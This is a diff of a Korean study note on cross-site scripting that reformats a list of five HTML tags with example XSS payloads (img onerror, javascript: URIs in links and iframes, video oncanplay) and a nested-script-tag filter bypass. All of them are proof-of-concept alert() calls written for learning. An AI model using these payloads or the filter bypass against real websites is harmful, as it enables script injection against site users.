@@ -14,15 +14,15 @@ DOM XSS도 있는데 얘는 홈페이지 URL을 통해서 공격하는거라고 
 
 ## XSS에 이용되는 대표적인 태그 5가지
 
-1. 가장 기본적인 태그 : \<script\>\</script\>
-1-1 script 태그를 일차적으로 필터링하는 것을 우회하는 법 : <scr<script>ipt>alert("xss");</scr</script>ipt>
-2. HTML 태그1 이미지 태그 : <img>
-2-1 예제 : \<img src="x" onerror=alert(1)\>
-      예제2 : <img src="javascript:alert(1)">
-3. HTML 태그2 하이퍼링크 태그 : <a></a>
-3-1 예제 : <a href="javascript:alert(1)">xss</a>
-      예제2 : <a onmouseover=alert(1)>xss</a>
-4. HTML 태그3 iframe 태그 : <iframe></iframe>
+1. 가장 기본적인 태그 : \<script\>\</script\><br>
+    1-1 script 태그를 일차적으로 필터링하는 것을 우회하는 법 : <scr<script>ipt>alert("xss");</scr</script>ipt>
+2. HTML 태그1 이미지 태그 : \<img\><br>
+    2-1 예제 : \<img src="x" onerror=alert(1)\><br>
+        예제2 : \<img src="javascript:alert(1)"\>
+3. HTML 태그2 하이퍼링크 태그 : \<a\>\</a\><br>
+    3-1 예제 : \<a href="javascript:alert(1)"\>xss\</a\><br>
+        예제2 : \<a onmouseover=alert(1)\>xss\</a\>
+4. HTML 태그3 iframe 태그 : <iframe></iframe><br>
 4-1 예제 : <iframe src="javascript:alert(1)" width="0" height="0"></iframe>
-5. HTML 태그4 video 태그 : <video></video>
-5-1 예제 : <video oncanplay=alert(1)><source src="validvideo.mp4" type="video/mp4"></video>
+5. HTML 태그4 video 태그 : \<video\>\</video\><br>
+5-1 예제 : \<video oncanplay=alert(1)\>\<source src="validvideo.mp4" type="video/mp4"\>\</video\>
